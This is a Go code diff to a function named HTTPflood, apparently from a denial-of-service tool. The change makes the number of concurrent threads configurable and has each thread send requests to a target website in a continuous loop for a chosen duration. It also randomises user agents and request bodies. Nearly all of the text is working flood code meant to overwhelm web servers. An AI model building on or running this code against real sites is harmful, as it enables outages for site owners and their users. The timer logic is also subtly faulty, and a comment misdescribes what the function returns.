@@ -6,6 +6,7 @@ import (
 	"fmt"
 	"net/http"
 	"sync"
+	"time"
 
 	"github.com/corpix/uarand"
 )
@@ -14,24 +15,29 @@ var wg sync.WaitGroup
 
 // HTTPFlood is a function that sends a request to the specified URL
 // and returns the response time in milliseconds
-func HTTPflood(website string, reqMethod string, numRequests int, size int) {
+func HTTPflood(website string, reqMethod string, size int, threads int, duration int) {
 
 	// Generate a random request body with the specified size
 	body := generateRandomBody(size)
 
+	ticker := time.NewTicker(time.Duration(duration) * time.Second)
+
 	// create a goroutine for each request
 
-	// divide numrequests by four
-	workload := numRequests / 4
-
 	// loop 4 times
-	for i := 0; i < 4; i++ {
+	for i := 0; i < threads; i++ {
 		wg.Add(1)
 		go func() {
 			defer wg.Done()
 			// loop workload times
-			for j := 0; j < workload; j++ {
-				requestFlood(reqMethod, website, body)
+			for {
+				select {
+				case <-ticker.C:
+					return
+				default:
+
+					requestFlood(reqMethod, website, body)
+				}
 			}
 		}()
 	}
